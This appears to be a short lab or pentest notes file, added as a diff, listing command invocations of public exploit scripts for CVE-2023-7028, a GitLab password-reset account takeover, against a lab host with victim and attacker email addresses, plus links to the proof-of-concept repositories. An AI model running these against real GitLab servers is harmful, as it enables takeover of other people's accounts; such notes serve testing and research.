@@ -1,0 +1,10 @@
+python3 exploit.py \
+    -u https://gitlab.lab.local \
+    -t victim@lab.local \
+    -e attacker@lab.local
+
+https://github.com/Vozec/CVE-2023-7028/
+
+./cve-2023-7028.sh https://gitlab.lab.local victim@lab.local attacker@lab.local
+
+https://github.com/duy-31/CVE-2023-7028/
